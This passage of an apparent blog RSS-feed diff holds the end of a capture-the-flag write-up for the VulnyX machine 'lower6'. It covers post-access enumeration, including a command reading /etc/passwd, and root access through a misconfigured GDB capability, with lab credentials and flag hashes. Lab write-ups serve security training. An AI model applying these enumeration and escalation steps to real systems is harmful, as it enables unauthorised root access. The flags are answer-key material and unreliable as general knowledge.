+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>killer
+</span></span></code></pre></div><hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="checking-sudo-permissions">Checking Sudo Permissions</h3>
+<p>After obtaining access, I started the usual privilege-escalation enumeration.</p>
+<p>First, I checked whether the user had any sudo permissions.</p>
+<p><img alt="Checking sudo permissions" loading="lazy" src="/images/vulnyx/lower6/no_sudo.png"></p>
+<p>There were no sudo or doas permissions.</p>
+<h3 id="checking-groups">Checking Groups</h3>
+<p>I also checked the groups associated with the current user.</p>
+<p><img alt="Checking user groups" loading="lazy" src="/images/vulnyx/lower6/groups.png"></p>
+<p>Nothing particularly interesting was found.</p>
+<h3 id="checking-other-users">Checking Other Users</h3>
+<p>Next, I inspected the local user accounts.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/passwd | grep sh$
+</span></span></code></pre></div><p><img alt="Checking local users" loading="lazy" src="/images/vulnyx/lower6/no_users.png"></p>
+<p>There were no other interesting user accounts besides <code>killer</code>.</p>
+<h3 id="discovering-the-gdb-misconfiguration">Discovering the GDB Misconfiguration</h3>
+<p>During further privilege-escalation enumeration, I discovered an interesting configuration involving GDB.</p>
+<p>GDB had a privilege-related capability that could potentially allow privilege escalation.</p>
+<p><img alt="Finding the GDB capability" loading="lazy" src="/images/vulnyx/lower6/fnd_gdb_cap_setuid.png"></p>
+<p>This was the key finding.</p>
+<hr>
+<h3 id="obtaining-root-access">Obtaining Root Access</h3>
+<p>I investigated the GDB capability and its interaction with process privileges.</p>
+<p>The misconfiguration provided a path to execute commands with elevated privileges.</p>
+<p>I used this finding to obtain a root shell.</p>
+<p><img alt="GDB privilege escalation" loading="lazy" src="/images/vulnyx/lower6/gdb_to_root.png"></p>
+<p>I successfully obtained root access!</p>
+<p><img alt="Root shell" loading="lazy" src="/images/vulnyx/lower6/root.png"></p>
+<hr>
+<h2 id="attack-path-summary">Attack Path Summary</h2>
+<ol>
+<li>Enumerate the target and discover SSH and Redis.</li>
+<li>Investigate Redis and discover useful credentials.</li>
+<li>Obtain SSH access as <code>killer</code>.</li>
+<li>Check sudo permissions, groups, and local users.</li>
+<li>Discover the privilege-related GDB capability.</li>
+<li>Abuse the misconfiguration to obtain root access.</li>
+</ol>
+<hr>
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ul>
+<li>Always investigate exposed Redis services.</li>
+<li>Redis databases may contain sensitive information and credentials.</li>
+<li>Reuse discovered credentials to investigate other exposed services.</li>
+<li>Always check sudo permissions, groups, and local users after obtaining access.</li>
+<li>Linux capabilities are an important part of privilege-escalation enumeration.</li>
+<li>Pay particular attention to unusual capabilities assigned to debugging tools such as GDB.</li>
+</ul>
+<p>This machine was a good example of how exposed Redis information can lead to initial access, while an unusual Linux capability can provide a path to root.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>killer:ShadoeMaze@9
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:8ec061fc51f064186d2b0661c004be93
+</span></span><span style="display:flex;"><span>root:03f4adf5855fe3a1e0df4b0c885ec67a
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
